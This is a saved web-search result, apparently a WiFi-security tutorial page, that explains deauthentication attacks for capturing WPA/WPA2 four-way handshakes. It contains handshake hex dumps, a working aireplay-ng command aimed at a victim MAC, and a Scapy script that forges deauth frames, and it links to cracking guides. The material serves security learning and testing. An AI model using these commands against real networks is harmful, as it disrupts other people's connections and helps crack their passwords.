@@ -1,0 +1,140 @@
+# WebSearch 完整正文
+# query: packetlife.net wifi pcap samples deauthentication handshake capture download
+# index: 6
+
+## Deauthentication attack
+
+Use one of the methods below to force devices on the target network, if any, to de-authenticate. When re-authenticating, a four-way handshake is exchanged between the client and the AP, which can be captured easily. The deauthenticated target may only remark a short network disruption, but nothing more. This attack is only feasible for WPA/WPA2 *PSK*, as WPA3 and other authentication methods are not vulnerable.
+
+ⓘ Example: Four-Way Handshake (4WHS)
+
+Note: A four-way handshake can be analysed using Wireshark or
+tcpdump, filtering for eapol messages or better filtering for ether proto 0x888e and ether host $BSSID # link-type IEEE802_11_RADIO (802.11 plus radiotap header)
+tcpdump "ether proto 0x888e and ether host $BSSID" -I -c 4 -i en0 -vvv -e -A -XX
+
+4WHS (Message 1 of 4)
+
+tsft 1.0 Mb/s 2422 MHz 11g -46dBm signal -91dBm noise antenna 0 314us CF +QoS DA:ZZ:ZZ:ZZ:ZZ:ZZ:ZZ (oui Unknown) BSSID:XX:XX:XX:XX:XX:XX (oui Unknown) SA:XX:XX:XX:XX:XX:XX (oui Unknown) LLC, dsap SNAP (0xaa) Individual, ssap SNAP (0xaa) Command, ctrl 0x03: oui Ethernet (0x000000), ethertype EAPOL (0x888e), length 99: EAPOL key (3) v1, len 95
+  0x0000:  0000 3600 6f08 00c0 0100 0040 c46e 00fc  ..6.o......@.n..
+  0x0010:  8165 aa01 0000 0000 1002 7609 8004 d2a5  .e........v.....
+  0x0020:  0000 0010 1800 0300 0200 0000 0010 1803  ................
+  0x0030:  0400 d7a9 938d 8802 3a01 40d3 ae63 32dc  ........:.@..c2.
+  0x0040:  98da c46e 00fc 98da c46e 00fc 0000 0000  ...n.....n......
+  0x0050:  aaaa 0300 0000 888e 0103 005f 0200 8a00  ..........._....
+  0x0060:  1000 0000 0000 0000 01ff e614 7014 d7a9  ............p...
+  0x0070:  6e6c 5e24 b316 59fe 535f 3c12 c4f9 59f1  nl^$..Y.S_<...Y.
+  0x0080:  e125 8fce 7dc3 1325 a900 0000 0000 0000  .%..}..%........
+  0x0090:  0000 0000 0000 0000 0000 0000 0000 0000  ................
+  0x00a0:  0000 0000 0000 0000 0000 0000 0000 0000  ................
+  0x00b0:  0000 0000 0000 0000 0000 0041 e6a6 5d    ...........A..]
+
+4WHS (Message 2 of 4)
+
+tsft 1.0 Mb/s 2422 MHz 11g -20dBm signal -91dBm noise antenna 0 314us CF +QoS BSSID:XX:XX:XX:XX:XX:XX (oui Unknown) SA:ZZ:ZZ:ZZ:ZZ:ZZ:ZZ (oui Unknown) DA:XX:XX:XX:XX:XX:XX (oui Unknown) LLC, dsap SNAP (0xaa) Individual, ssap SNAP (0xaa) Command, ctrl 0x03: oui Ethernet (0x000000), ethertype EAPOL (0x888e), length 121: EAPOL key (3) v1, len 117
+  0x0000:  0000 3600 6f08 00c0 0100 0040 c46e 00fc  ..6.o......@.n..
+  0x0010:  1a76 aa01 0000 0000 1002 7609 8004 eca5  .v........v.....
+  0x0020:  0001 0010 1800 0300 0200 0000 0010 1803  ................
+  0x0030:  0400 4355 fdb7 8801 3a01 98da c46e 00fc  ..CU....:....n..
+  0x0040:  40d3 ae63 32dc 98da c46e 00fc 0000 0600  @..c2....n......
+  0x0050:  aaaa 0300 0000 888e 0103 0075 0201 0a00  ...........u....
+  0x0060:  0000 0000 0000 0000 01bc 67eb 5bfb 4355  ..........g.[.CU
+  0x0070:  f0cc b3f9 bfe5 609d 611e b79f 7451 ccb8  ......`.a...tQ..
+  0x0080:  841c 7d17 dde7 0c47 3300 0000 0000 0000  ..}....G3.......
+  0x0090:  0000 0000 0000 0000 0000 0000 0000 0000  ................
+  0x00a0:  0000 0000 0000 0000 0051 17b2 89fc 6428  .........Q....d(
+  0x00b0:  2564 ab92 3571 a67f af00 1630 1401 0000  %d..5q.....0....
+  0x00c0:  0fac 0401 0000 0fac 0401 0000 0fac 0200  ................
+  0x00d0:  0010 afc4 e7                             .....
+
+4WHS (Message 3 of 4)
+
+tsft 1.0 Mb/s 2422 MHz 11g -46dBm signal -91dBm noise antenna 0 314us CF +QoS DA:ZZ:ZZ:ZZ:ZZ:ZZ:ZZ (oui Unknown) BSSID:XX:XX:XX:XX:XX:XX (oui Unknown) SA:XX:XX:XX:XX:XX:XX (oui Unknown) LLC, dsap SNAP (0xaa) Individual, ssap SNAP (0xaa) Command, ctrl 0x03: oui Ethernet (0x000000), ethertype EAPOL (0x888e), length 155: EAPOL key (3) v1, len 151
+  0x0000:  0000 3600 6f08 00c0 0100 0040 c46e 00fc  ..6.o......@.n..
+  0x0010:  6f80 aa01 0000 0000 1002 7609 8004 d2a5  o.........v.....
+  0x0020:  0013 0010 1800 0300 0200 0000 0010 1803  ................
+  0x0030:  0400 d7a9 e7e8 8802 3a01 40d3 ae63 32dc  ........:.@..c2.
+  0x0040:  98da c46e 00fc 98da c46e 00fc 1000 0000  ...n.....n......
+  0x0050:  aaaa 0300 0000 888e 0103 0097 0213 ca00  ................
+  0x0060:  1000 0000 0000 0000 02ff e614 7014 d7a9  ............p...
+  0x0070:  6e6c 5e24 b316 59fe 535f 3c12 c4f9 59f1  nl^$..Y.S_<...Y.
+  0x0080:  e125 8fce 7dc3 1325 a900 0000 0000 0000  .%..}..%........
+  0x0090:  0000 0000 0000 0000 0000 0100 0000 0000  ................
+  0x00a0:  0000 0000 0000 0000 00e4 ef65 1d4f f0c1  ...........e.O..
+  0x00b0:  62be d858 a5ed dab9 bf00 38de c04c 2c9d  b..X......8..L,.
+  0x00c0:  9696 fe73 cfd1 8927 51cd 07ed f4ee c8a4  ...s...'Q.......
+  0x00d0:  8e5b 96a4 733a d9dc 6c0c e352 f3a2 f1c6  .[..s:..l..R....
+  0x00e0:  4a7a 2fde e3d3 9d29 e8ea 169e 551e 73b3  Jz/....)....U.s.
+  0x00f0:  43f9 a8a8 bc98 d2                        C......
+
+4WHS (Message 4 of 4)
+
+tsft 1.0 Mb/s 2422 MHz 11g -20dBm signal -91dBm noise antenna 0 314us CF +QoS BSSID:XX:XX:XX:XX:XX:XX (oui Unknown) SA:ZZ:ZZ:ZZ:ZZ:ZZ:ZZ (oui Unknown) DA:XX:XX:XX:XX:XX:XX (oui Unknown) LLC, dsap SNAP (0xaa) Individual, ssap SNAP (0xaa) Command, ctrl 0x03: oui Ethernet (0x000000), ethertype EAPOL (0x888e), length 99: EAPOL key (3) v1, len 95
+  0x0000:  0000 3600 6f08 00c0 0100 0040 c46e 00fc  ..6.o......@.n..
+  0x0010:  cc8d aa01 0000 0000 1002 7609 8004 eca5  ..........v.....
+  0x0020:  0003 0010 1800 0300 0200 0000 0010 1803  ................
+  0x0030:  0400 0000 938d 8801 3a01 98da c46e 00fc  ........:....n..
+  0x0040:  40d3 ae63 32dc 98da c46e 00fc 1000 0600  @..c2....n......
+  0x0050:  aaaa 0300 0000 888e 0103 005f 0203 0a00  ..........._....
+  0x0060:  0000 0000 0000 0000 0200 0000 0000 0000  ................
+  0x0070:  0000 0000 0000 0000 0000 0000 0000 0000  ................
+  0x0080:  0000 0000 0000 0000 0000 0000 0000 0000  ................
+  0x0090:  0000 0000 0000 0000 0000 0000 0000 0000  ................
+  0x00a0:  0000 0000 0000 0000 0009 4d26 1f94 47b2  ..........M&..G.
+  0x00b0:  8fcb 0e44 a9b7 3cea 4500 002c f10f 7c    ...D..<.E..,..|
+
+Warning: Deauther are often mistakenly described as a jammer, even though that is not the case.
+
+### Aircrack-ng
+aireplay-ng -0 1 -a $BSSID -c $VICTIM_MAC wlan0mon
+
+Explanation: -0 starts the deauthentication mode with a count of 1, that means it will be 1 deauthentication Packet sent. The Operator -a $BSSID is the MAC Address of our router -c shows the Victim mac we want to deauthenticate.
+
+### Scapy
+
+Use this automated script usingaircrack-ng and scapy. Alternatively use scapy to manually execute a deauthentication attack, as shown below.
+
+# Configuration
+station = "ff:ff:ff:ff:ff:ff"
+bssid = "00:00:00:00:00:00"
+interface = "wlan0mon"
+
+# Craft and send 802.11 frame
+dot11 = Dot11(addr1=station, addr2=bssid, addr3=bssid)
+packet = RadioTap()/dot11/Dot11Deauth(reason=7)
+sendp(packet, inter=0.1, count=1, iface=interface, verbose=1)
+
+Note:
+$STA may be ff:ff:ff:ff:ff:ff. MAC’s must be lowercase!
+
+### D-Stike Deauther
+
+D-Stike provides a range of ESP8266 based development board, which come installed with the latest ESP8266 Deauther software developed by Spacehuhn. The source code is availabel on Github. With this software, you can perform different attacks to test WiFi networks. One of them is the deauthentication attack.
+
+### Other tools
+
+JamWiFi is a Software with GUI, which allows you to select one or more nearby wireless networks, thereupon presenting a list of clients which are currently active on the network(s). Furthermore, JamWiFi allows you to disconnect clients by performing a deauthentication attack.
+
+# Used Hardware
+
+- Notebook, Ubuntu 18.04 bionic amd64, Intel Wireless (Intel AC-7260)
+- Lenovo Thinkpad X1 Yoga G2, Kali Linux 2020.4, Intel Wireless (Intel AC-8265)
+- MacBook Pro (15-inch, 2017), macOS 10.14.6, Airport Extreme (Broadcom BCM43xx)
+- MacBook Pro (16-inch, 2019), macOS 11.1, Airport Extreme (Broadcom BCM4364)
+- HP ZBook Fury 16 G9 Mobile Workstation, Arch Linux on Kernel: 6.12.1, Intel Wireless (Alder Lake-S PCH CNVi WiFi)
+- DSTIKE Deauther Watch V1
+
+# Courses
+
+- Campus Cyber Security Team WiFi Hacking 21.06.2019
+
+# References
+
+- https://www.aircrack-ng.org/doku.php?id=cracking_wpa (Accessed 10. April 2020)
+- https://www.aircrack-ng.org/doku.php#aircrack-ng_suite1 (Accessed 10. April 2020)
+- https://www.netspotapp.com/wifi-encryption-and-security.html (Accessed 10. April 2020)
+- https://louisabraham.github.io/articles/WPA-wifi-cracking-MBP.html (Accessed 10. April 2020)
+- http://www.saltwaterc.eu/capturing-wpa-handshakes-with-os-x.html (Accessed 10. April 2020)
+- https://github.com/brannondorsey/wifi-cracking (Accessed 10. April 2020)
+- https://hashcat.net/cap2hccapx/ (Accessed 10. April 2020)
+- https://hashcat.net/wiki/doku.php?id=cracking_wpawpa2 (Accessed 10. April 2020)
+- https://github.com/derv82/wifite2 (Accessed 20. January 2021)
